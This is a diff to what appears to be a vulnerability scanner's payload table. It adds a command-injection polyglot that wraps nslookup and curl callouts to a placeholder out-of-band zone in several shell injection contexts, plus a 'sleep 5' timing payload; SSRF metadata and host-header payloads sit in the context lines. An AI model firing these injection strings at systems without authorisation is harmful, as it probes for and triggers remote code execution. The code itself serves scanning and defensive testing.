@@ -36,6 +36,32 @@ PAYLOADS: dict[str, str] = {
     "host-header/evil": "evil-xfh.example",
     # --- ssrf (metadata target sits in the query value, not a destination) ---
     "ssrf/metadata": "http://169.254.169.254/latest/meta-data/",
+    # --- command-injection / RCE -------------------------------------------
+    # OOB polyglot: a single benign DNS/HTTP callout wrapped in EVERY common
+    # injection context (`;` `|` `&&` `$(...)` backtick newline), Linux+Windows
+    # (nslookup works on both; curl is the HTTP egress fallback). The per-lead
+    # UNGUESSABLE token `{{marker}}` (minted by the executor, also set as the
+    # oracle marker) is the leftmost DNS label, so a wired collaborator that
+    # observes it has proof THIS lead executed code. No destructive command is
+    # ever issued -- a name lookup / HTTP GET only. The `.oob` zone is a
+    # placeholder the wired collaborator substitutes for its registered canary
+    # zone (same deferred-infra convention as ssrf/url-param: weak until a
+    # real collaborator is wired). One marker is reused across contexts so the
+    # callback token is identical whichever context actually executes.
+    "command-injection/oob-dns": (
+        ";nslookup {{marker}}.oob;"
+        "|nslookup {{marker}}.oob|"
+        "&&nslookup {{marker}}.oob&&"
+        "$(curl -s {{marker}}.oob)"
+        "`nslookup {{marker}}.oob`"
+        "\nnslookup {{marker}}.oob\n"
+    ),
+    # Time-based fallback for when OOB egress is blocked: a bounded `sleep 5`
+    # (<= PAYLOAD_SLEEP_MAX_S, enforced by payload_gate) in the `;` context.
+    # The oracle re-tests across the other contexts + a `ping -c` variant (for
+    # hosts without /bin/sleep) via its confirm list; the `time` oracle judges
+    # latency against a measured baseline only, never the response body.
+    "command-injection/time-sleep": ";sleep 5;",
 }
 
 
